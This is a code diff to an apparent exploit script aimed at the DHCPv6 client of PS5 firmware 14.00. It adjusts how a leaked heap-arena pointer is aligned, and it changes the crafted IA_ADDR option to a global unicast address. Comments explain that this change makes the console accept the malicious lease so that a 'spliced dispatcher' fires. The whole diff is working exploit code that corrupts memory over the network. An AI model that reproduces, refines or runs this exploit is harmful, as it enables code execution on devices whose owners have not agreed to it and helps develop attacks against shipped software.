@@ -522,11 +522,11 @@ def derive_N(addr, pref, valid, fw):
     N = bk - fw['buf_hdr']
     n_lo, n_hi = fw['n_range']
 
-    # zh patch: auto-IP mode leaks N with low-bit noise (e.g. 0x80b0b4828) -> snap down to arena alignment.
+    # zh patch: auto-IP mode may leak N with low-bit noise -> snap down to arena alignment
     if N % fw['n_align'] != 0:
         _raw = N
         N = N - (N % fw['n_align'])
-        vprint(f'  [LEAK] NOTE: auto-IP unaligned leak 0x{_raw:x}; snapped down to 0x{N:x}')
+        vprint(f'  [LEAK] NOTE: unaligned leak 0x{_raw:x}; snapped down to 0x{N:x}')
     if False and N % fw['n_align'] != 0:
         vprint(f'  [LEAK] REJECT: N=0x{N:x} not aligned to 0x{fw["n_align"]:x} '
                f'(N % align = 0x{N % fw["n_align"]:x})')
@@ -559,7 +559,12 @@ def craft_exploit(N, txid, cid, iaid, message, fw):
     opt_sid = dhcp6_option(OPT_SERVERID, server_duid())
     ia_data = iaid + struct.pack('>II', 3600, 5400)
     ia_data += struct.pack('>HH', OPT_IA_ADDR, 24)
-    ia_data += b'\xfe\x80\x00\x00' + b'\x00' * 12 + b'\x00\x00\x00\x01'
+    # Global-unicast IA_ADDR (2001:db8::1). 14.00's dhcp6_recv OPT_IA_ADDR accept
+    # gate requires (addr[0] & 0xe0) == 0x20; a link-local fe80:: is rejected, so
+    # the PS5 never accepts the lease, never re-arms the timer, and the spliced
+    # dispatcher never fires. Matches the global address craft_oob_advertise and
+    # craft_short_reply already use.
+    ia_data += b'\x20\x01\x0d\xb8' + b'\x00' * 12 + b'\x00\x00\x00\x01'
     ia_data += struct.pack('>II', 300, 600)
     opt_ia = dhcp6_option(OPT_IA_NA, ia_data)
     opt_st = dhcp6_option(OPT_STATUS, struct.pack('>H', 0))
